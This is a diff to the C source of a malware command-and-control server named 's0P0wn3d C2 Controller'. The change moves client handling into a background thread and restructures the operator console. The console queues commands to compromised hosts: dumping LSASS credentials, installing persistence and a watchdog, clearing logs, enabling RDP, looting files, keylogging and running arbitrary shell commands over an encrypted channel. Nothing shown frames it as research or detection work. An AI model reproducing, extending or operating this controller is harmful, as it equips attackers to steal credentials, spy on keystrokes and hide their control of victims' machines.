@@ -405,23 +405,40 @@ static void handle_request(int client_fd, const char *client_addr)
     send(client_fd, resp, len, 0);
 }
 
-/* ── Thread per connection (POSIX) ─────────────────────────────────── */
+/* ── Server thread ────────────────────────────────────────────────── */
 
-#ifndef _WIN32
-static void *handle_client(void *arg)
-{
-    int fd = *(int *)arg;
-    free(arg);
-    char addr[INET_ADDRSTRLEN] = "?";
-    struct sockaddr_in client_addr;
-    socklen_t addr_len = sizeof(client_addr);
-    if (getpeername(fd, (struct sockaddr *)&client_addr, &addr_len) == 0)
-        inet_ntop(AF_INET, &client_addr.sin_addr, addr, sizeof(addr));
-    handle_request(fd, addr);
-    close(fd);
-    return NULL;
-}
+static int g_server_fd = -1;
+static volatile int g_running = 1;
+
+#ifdef _WIN32
+static DWORD WINAPI server_thread(LPVOID arg)
+#else
+static void *server_thread(void *arg)
 #endif
+{
+    (void)arg;
+    while (g_running) {
+        struct sockaddr_in client_addr;
+        socklen_t client_len = sizeof(client_addr);
+        int client_fd = accept(g_server_fd,
+                               (struct sockaddr *)&client_addr, &client_len);
+        if (client_fd >= 0) {
+            char addr_str[INET_ADDRSTRLEN];
+            inet_ntop(AF_INET, &client_addr.sin_addr, addr_str, sizeof(addr_str));
+            handle_request(client_fd, addr_str);
+#ifdef _WIN32
+            closesocket(client_fd);
+#else
+            close(client_fd);
+#endif
+        }
+    }
+#ifdef _WIN32
+    return 0;
+#else
+    return NULL;
+#endif
+}
 
 /* ── CLI ───────────────────────────────────────────────────────────── */
 
@@ -489,8 +506,28 @@ int main(void)
         return 1;
     }
 
+    /* Set accept timeout so server thread can check g_running */
+#ifdef _WIN32
+    DWORD timeout = 1000;
+    setsockopt(server_fd, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout, sizeof(timeout));
+#else
+    struct timeval tv = { 1, 0 };
+    setsockopt(server_fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+#endif
+
+    g_server_fd = server_fd;
+
+    /* Start server thread */
+#ifdef _WIN32
+    CreateThread(NULL, 0, server_thread, NULL, 0, NULL);
+#else
+    pthread_t srv_thread;
+    pthread_create(&srv_thread, NULL, server_thread, NULL);
+    pthread_detach(srv_thread);
+#endif
+
     printf("╔══════════════════════════════════════════════════════════╗\n");
-    printf("║   s0P0wn3d C2 Controller — M3 (Credential Access)       ║\n");
+    printf("║   s0P0wn3d C2 Controller — M5 (Extended)                ║\n");
     printf("╚══════════════════════════════════════════════════════════╝\n");
     printf("[controller] listening on 0.0.0.0:%d\n", C2_PORT);
     printf("[controller] crypto: RSA-2048-OAEP + AES-256-CBC\n");
@@ -501,178 +538,156 @@ int main(void)
     int running = 1;
 
     while (running) {
-#ifdef _WIN32
-        DWORD timeout = 1000;
-        setsockopt(server_fd, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout, sizeof(timeout));
-#else
-        struct timeval tv = { 1, 0 };
-        setsockopt(server_fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
-#endif
+        printf("s0p0wn3d> ");
+        fflush(stdout);
 
-        if (fgets(line, sizeof(line), stdin)) {
-            line[strcspn(line, "\r\n")] = '\0';
-            if (line[0] == '\0') continue;
+        if (!fgets(line, sizeof(line), stdin))
+            break;
 
-            if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0) {
-                running = 0;
-                break;
-            }
-            if (strcmp(line, "help") == 0 || strcmp(line, "?") == 0) {
-                print_help();
-                continue;
-            }
-            if (strcmp(line, "sessions") == 0) {
-                session_list();
-                continue;
-            }
-            if (strcmp(line, "status") == 0) {
-                printf("[controller] RSA key: %s\n", g_crypto.key_generated ? "generated" : "missing");
-                int keys = 0;
-                for (int i = 0; i < MAX_SESSIONS; i++)
-                    if (session_key_set[i]) keys++;
-                printf("[controller] Active session keys: %d\n", keys);
-                continue;
-            }
-            if (strcmp(line, "creds") == 0) {
-                session_t *s = session_first_active();
-                if (s) {
-                    int seq = session_next_seq(s->id);
-                    queue_command(CMD_CREDS, "", seq);
-                    printf("[controller] queued: creds (LSASS dump) → %s (seq %d)\n", s->id, seq);
-                } else {
-                    queue_command(CMD_CREDS, "", 1);
-                    printf("[controller] queued: creds (LSASS dump) (no session yet)\n");
-                }
-                continue;
-            }
-            if (strcmp(line, "shell_stop") == 0) {
-                session_t *s = session_first_active();
-                if (s) {
-                    int seq = session_next_seq(s->id);
-                    queue_command(CMD_SHELL_STOP, "", seq);
-                    printf("[controller] queued: shell_stop (seq %d)\n", seq);
-                } else {
-                    printf("[controller] no active session\n");
-                }
-                continue;
-            }
-            if (strcmp(line, "info") == 0) {
-                session_t *s = session_first_active();
-                if (s) {
-                    int seq = session_next_seq(s->id);
-                    queue_command(CMD_INFO, "", seq);
-                    printf("[controller] queued: info (seq %d)\n", seq);
-                } else {
-                    printf("[controller] no active session\n");
-                }
-                continue;
-            }
-            if (strcmp(line, "persist") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_PERSIST, "", seq);
-                printf("[controller] queued: persist (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "unpersist") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_UNPERSIST, "", seq);
-                printf("[controller] queued: unpersist (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "watchdog") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_WATCHDOG, "", seq);
-                printf("[controller] queued: watchdog install (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "watchdog_stop") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_WATCHDOG_STOP, "", seq);
-                printf("[controller] queued: watchdog uninstall (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "clean_logs") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_CLEAN_LOGS, "", seq);
-                printf("[controller] queued: clean_logs (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "rdp_on") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_RDP_ON, "", seq);
-                printf("[controller] queued: rdp_on (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "rdp_off") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_RDP_OFF, "", seq);
-                printf("[controller] queued: rdp_off (seq %d)\n", seq);
-                continue;
-            }
-            if (strncmp(line, "loot", 4) == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                const char *path = (line[4] == ' ' && line[5]) ? line + 5 : "";
-                queue_command(CMD_LOOT, path, seq);
-                printf("[controller] queued: loot (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "keylog_start") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_KEYLOG_START, "", seq);
-                printf("[controller] queued: keylog_start (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "keylog_stop") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_KEYLOG_STOP, "", seq);
-                printf("[controller] queued: keylog_stop (seq %d)\n", seq);
-                continue;
-            }
-            if (strcmp(line, "keylog_read") == 0) {
-                session_t *s = session_first_active();
-                int seq = s ? session_next_seq(s->id) : 1;
-                queue_command(CMD_KEYLOG_READ, "", seq);
-                printf("[controller] queued: keylog_read (seq %d)\n", seq);
-                continue;
-            }
+        line[strcspn(line, "\r\n")] = '\0';
+        if (line[0] == '\0') continue;
 
-            /* Default: shell command */
+        if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0) {
+            running = 0;
+            break;
+        }
+        if (strcmp(line, "help") == 0 || strcmp(line, "?") == 0) {
+            print_help();
+            continue;
+        }
+        if (strcmp(line, "sessions") == 0) {
+            session_list();
+            continue;
+        }
+        if (strcmp(line, "status") == 0) {
+            printf("[controller] RSA key: %s\n", g_crypto.key_generated ? "generated" : "missing");
+            int keys = 0;
+            for (int i = 0; i < MAX_SESSIONS; i++)
+                if (session_key_set[i]) keys++;
+            printf("[controller] Active session keys: %d\n", keys);
+            continue;
+        }
+        if (strcmp(line, "creds") == 0) {
+            session_t *s = session_first_active();
+            if (s) {
+                int seq = session_next_seq(s->id);
+                queue_command(CMD_CREDS, "", seq);
+                printf("[controller] queued: creds (LSASS dump) → %s (seq %d)\n", s->id, seq);
+            } else {
+                queue_command(CMD_CREDS, "", 1);
+                printf("[controller] queued: creds (LSASS dump) (no session yet)\n");
+            }
+            continue;
+        }
+        if (strcmp(line, "shell_stop") == 0) {
+            session_t *s = session_first_active();
+            if (s) {
+                int seq = session_next_seq(s->id);
+                queue_command(CMD_SHELL_STOP, "", seq);
+                printf("[controller] queued: shell_stop (seq %d)\n", seq);
+            } else {
+                printf("[controller] no active session\n");
+            }
+            continue;
+        }
+        if (strcmp(line, "info") == 0) {
+            session_t *s = session_first_active();
+            if (s) {
+                int seq = session_next_seq(s->id);
+                queue_command(CMD_INFO, "", seq);
+                printf("[controller] queued: info (seq %d)\n", seq);
+            } else {
+                printf("[controller] no active session\n");
+            }
+            continue;
+        }
+        if (strcmp(line, "persist") == 0) {
             session_t *s = session_first_active();
             int seq = s ? session_next_seq(s->id) : 1;
-            queue_command(CMD_SHELL, line, seq);
-            printf("[controller] queued: shell \"%s\" (seq %d)\n", line, seq);
+            queue_command(CMD_PERSIST, "", seq);
+            printf("[controller] queued: persist (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "unpersist") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_UNPERSIST, "", seq);
+            printf("[controller] queued: unpersist (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "watchdog") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_WATCHDOG, "", seq);
+            printf("[controller] queued: watchdog install (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "watchdog_stop") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_WATCHDOG_STOP, "", seq);
+            printf("[controller] queued: watchdog uninstall (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "clean_logs") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_CLEAN_LOGS, "", seq);
+            printf("[controller] queued: clean_logs (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "rdp_on") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_RDP_ON, "", seq);
+            printf("[controller] queued: rdp_on (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "rdp_off") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_RDP_OFF, "", seq);
+            printf("[controller] queued: rdp_off (seq %d)\n", seq);
+            continue;
+        }
+        if (strncmp(line, "loot", 4) == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            const char *path = (line[4] == ' ' && line[5]) ? line + 5 : "";
+            queue_command(CMD_LOOT, path, seq);
+            printf("[controller] queued: loot (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "keylog_start") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_KEYLOG_START, "", seq);
+            printf("[controller] queued: keylog_start (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "keylog_stop") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_KEYLOG_STOP, "", seq);
+            printf("[controller] queued: keylog_stop (seq %d)\n", seq);
+            continue;
+        }
+        if (strcmp(line, "keylog_read") == 0) {
+            session_t *s = session_first_active();
+            int seq = s ? session_next_seq(s->id) : 1;
+            queue_command(CMD_KEYLOG_READ, "", seq);
+            printf("[controller] queued: keylog_read (seq %d)\n", seq);
+            continue;
         }
 
-        struct sockaddr_in client_addr;
-        socklen_t client_len = sizeof(client_addr);
-        int client_fd = accept(server_fd, (struct sockaddr *)&client_addr, &client_len);
-
-        if (client_fd >= 0) {
-            char addr_str[INET_ADDRSTRLEN];
-            inet_ntop(AF_INET, &client_addr.sin_addr, addr_str, sizeof(addr_str));
-
-#ifdef _WIN32
-            handle_request(client_fd, addr_str);
-            closesocket(client_fd);
-#else
-            int *fd_ptr = malloc(sizeof(int));
-            *fd_ptr = client_fd;
-            pthread_t thread;
-            pthread_create(&thread, NULL, handle_client, fd_ptr);
-            pthread_detach(thread);
-#endif
-        }
+        /* Default: shell command */
+        session_t *s = session_first_active();
+        int seq = s ? session_next_seq(s->id) : 1;
+        queue_command(CMD_SHELL, line, seq);
+        printf("[controller] queued: shell \"%s\" (seq %d)\n", line, seq);
     }
+
+    g_running = 0;
 
 #ifdef _WIN32
     closesocket(server_fd);
